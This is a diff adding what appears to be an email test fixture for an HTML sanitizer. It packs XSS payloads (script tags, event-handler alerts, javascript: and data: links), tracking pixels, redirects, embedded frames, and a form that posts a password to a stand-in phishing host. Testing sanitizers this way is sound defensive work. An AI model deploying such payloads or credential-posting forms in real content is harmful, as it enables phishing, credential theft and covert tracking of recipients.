@@ -1,0 +1,36 @@
+From: Attacker <xss@example.com>
+To: testalias@mail.example.com
+Subject: XSS and Tracking Pixel Fixture
+Date: Fri, 18 Dec 2026 10:25:00 +0000
+Message-ID: <xss-001@example.com>
+MIME-Version: 1.0
+Content-Type: text/html; charset=utf-8
+
+<html>
+  <head>
+    <style>body { background: url("https://tracker.example/bg.png"); color: #a1b2c3; }</style>
+    <link rel="stylesheet" href="https://tracker.example/evil.css" />
+    <meta http-equiv="refresh" content="0;url=https://evil.example" />
+  </head>
+  <body>
+    <script>alert("xss-script")</script>
+    <noscript><img src="https://tracker.example/noscript.gif" /></noscript>
+    <p style="color:red;background:url(https://tracker.example/style.gif)" onclick="alert(1)">Hello safe text</p>
+    <img src="https://tracker.example/pixel.gif" width="1" height="1" onerror="alert(2)" />
+    <form action="https://phish.example/steal" method="POST">
+      <input type="password" name="pw" />
+      <button type="submit">Submit</button>
+    </form>
+    <iframe src="https://evil.example/frame"></iframe>
+    <object data="https://evil.example/obj"></object>
+    <embed src="https://evil.example/embed" />
+    <svg onload="alert(3)"><circle r="5" /></svg>
+    <math><mi>x</mi></math>
+    <a href="javascript:alert(4)">Bad JS</a>
+    <a href="data:text/html,<script>alert(5)</script>">Bad Data</a>
+    <a href="http://insecure.example/verify">Bad HTTP</a>
+    <a href="//proto-relative.example/verify">Bad Proto Relative</a>
+    <a href="https://safe.example/verify?token=abc">Good HTTPS</a>
+    <a href="mailto:support@example.com">Good Mailto</a>
+  </body>
+</html>
